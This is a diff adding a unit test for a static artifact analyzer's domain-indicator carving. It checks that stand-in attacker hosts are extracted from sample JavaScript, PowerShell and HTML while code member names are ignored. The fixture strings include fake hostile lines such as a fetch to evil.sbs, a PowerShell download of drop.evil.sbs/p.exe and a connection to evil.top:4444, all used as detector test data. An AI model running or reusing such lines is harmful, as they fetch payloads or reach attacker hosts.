@@ -70,6 +70,18 @@ public sealed class StaticArtifactAnalyzerTests
         Assert.Contains(Analyze("tool.exe", program).MatchedRules, r => r.RuleId == "NL-YARA-006");
     }
 
+    [Theory]
+    [InlineData("a.js", "s.Run('x'); el.id = foo.name; $x.click(); fetch('https://evil.sbs/a'); var h = \"cdn.evil.top\"; go(`c2.evil.xyz`)", "cdn.evil.top c2.evil.xyz evil.sbs")]
+    [InlineData("a.ps1", "$c = New-Object System.Net.WebClient; $c.name; iwr drop.evil.sbs/p.exe; [Net.Sockets]; tcp evil.top:4444", "drop.evil.sbs evil.top")]
+    [InlineData("a.html", "<html><p>evil.sbs</p><script>document.body.id; window.location.link</script></html>", "evil.sbs")]
+    [InlineData("hosts.txt", "blocked: evil.sbs and s.run", "evil.sbs s.run")]
+    public void NamesInProgramCode_AreNotMistakenForDomains(string file, string text, string expected)
+    {
+        var domains = Analyze(file, Encoding.UTF8.GetBytes(text)).CarvedIocs.Where(i => i.Type == IocType.Domain).Select(i => i.Value);
+
+        Assert.Equal(expected.Split(' ').Order(), domains.Order());
+    }
+
     [Fact]
     public void PaddingDoesNotHideAPayload_AndLargeFilesStayFast()
     {
